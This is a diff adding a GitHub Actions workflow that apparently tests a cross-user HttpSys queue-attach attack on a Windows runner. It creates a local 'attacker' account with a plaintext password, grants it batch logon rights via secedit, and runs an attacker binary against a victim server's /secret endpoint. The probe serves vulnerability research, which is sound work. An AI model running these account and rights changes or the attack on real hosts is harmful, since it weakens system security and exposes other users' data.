@@ -1,0 +1,67 @@
+name: L41 HttpSys cross-user final
+on:
+  push:
+    branches:
+      - 'apex-l41*'
+
+jobs:
+  final:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          net user attacker 'L41-Pass!234' /add 2>$null
+          net localgroup Users attacker /add 2>$null
+          $sid = (New-Object System.Security.Principal.NTAccount('attacker')).Translate([System.Security.Principal.SecurityIdentifier]).Value
+          secedit /export /cfg C:\sec-before.inf /quiet 2>$null
+          $cfg = Get-Content C:\sec-before.inf
+          $cfg = $cfg -replace '^SeBatchLogonRight\s*=.*$', "SeBatchLogonRight = *$sid"
+          if (-not ($cfg -match '^SeBatchLogonRight')) { $cfg += "SeBatchLogonRight = *$sid" }
+          $cfg | Set-Content C:\sec-after.inf
+          secedit /configure /db C:\sec.sdb /cfg C:\sec-after.inf /areas USER_RIGHTS /quiet 2>$null
+          dotnet build probe/l41/victim/L41Victim.csproj -c Release -v q 2>&1 | Select-Object -Last 1
+          dotnet build probe/l41/attacker/L41Attacker.csproj -c Release -v q 2>&1 | Select-Object -Last 1
+          Write-Host "BUILT"
+      - name: Victim + attacker attach attempt
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Continue'
+          $repo = (Get-Location).Path
+          $victimDll = Join-Path $repo 'probe\l41\victim\bin\Release\net11.0\L41Victim.dll'
+          $attackerDll = Join-Path $repo 'probe\l41\attacker\bin\Release\net11.0\L41Attacker.dll'
+          $attTemp = 'C:\Users\attacker\AppData\Local\Temp\l41-attacker-result.txt'
+          Remove-Item $attTemp -ErrorAction SilentlyContinue
+          Start-Process -FilePath dotnet -ArgumentList "`"$victimDll`"" -RedirectStandardOutput C:\l41-victim-out.txt -RedirectStandardError C:\l41-victim-err.txt -WindowStyle Hidden
+          Start-Sleep -Seconds 10
+          Write-Host '--- baseline ---'
+          try { (Invoke-WebRequest -UseBasicParsing http://localhost:5141/secret -TimeoutSec 5).Content } catch { "BASELINE_FAIL: $($_.Exception.Message)" }
+          Write-Host '--- queue evidence (admin) ---'
+          netsh http show servicestate view=requestq 2>&1 | Select-String -Pattern 'l41victim' | Select-Object -First 5
+          netsh http show urlacl 2>&1 | Select-String -Pattern '5141' | Select-Object -First 5
+          Write-Host '--- attacker (standard user) via Start-Process -Credential ---'
+          $pass = ConvertTo-SecureString 'L41-Pass!234' -AsPlainText -Force
+          $cred = New-Object System.Management.Automation.PSCredential ('attacker', $pass)
+          $p = $null
+          try {
+            $p = Start-Process -FilePath 'C:\Program Files\dotnet\dotnet.exe' -Credential $cred -ArgumentList "`"$attackerDll`" attach" -WorkingDirectory $repo -WindowStyle Hidden -PassThru -ErrorAction Stop
+            Write-Host "ATTACKER_PID=$($p.Id)"
+          } catch { Write-Host "ATTACKER_LAUNCH_ERR: $($_.Exception.Message)" }
+          Start-Sleep -Seconds 12
+          if ($p) { Write-Host "ATTACKER_HAS_EXITED=$($p.HasExited)"; if ($p.HasExited) { Write-Host "ATTACKER_EXIT=$($p.ExitCode)" } }
+          Write-Host '--- attacker result ---'
+          Get-Content $attTemp -ErrorAction SilentlyContinue
+          Write-Host '--- dotnet processes with owners ---'
+          Get-CimInstance Win32_Process -Filter "Name='dotnet.exe'" | ForEach-Object {
+            $o = Invoke-CimMethod -InputObject $_ -MethodName GetOwner -ErrorAction SilentlyContinue
+            "PID=$($_.ProcessId) USER=$($o.User) CMD=$($_.CommandLine)"
+          }
+          Write-Host '--- request while attacker attempt runs ---'
+          try { (Invoke-WebRequest -UseBasicParsing http://localhost:5141/secret -TimeoutSec 5).Content } catch { "REQ_FAIL: $($_.Exception.Message)" }
+          if ($p -and -not $p.HasExited) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue }
+          Write-Host '--- victim out after ---'; Get-Content C:\l41-victim-out.txt -ErrorAction SilentlyContinue | Select-Object -First 10
+          Write-Host '--- victim err after ---'; Get-Content C:\l41-victim-err.txt -ErrorAction SilentlyContinue | Select-Object -First 10
+          Get-Process dotnet -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          true
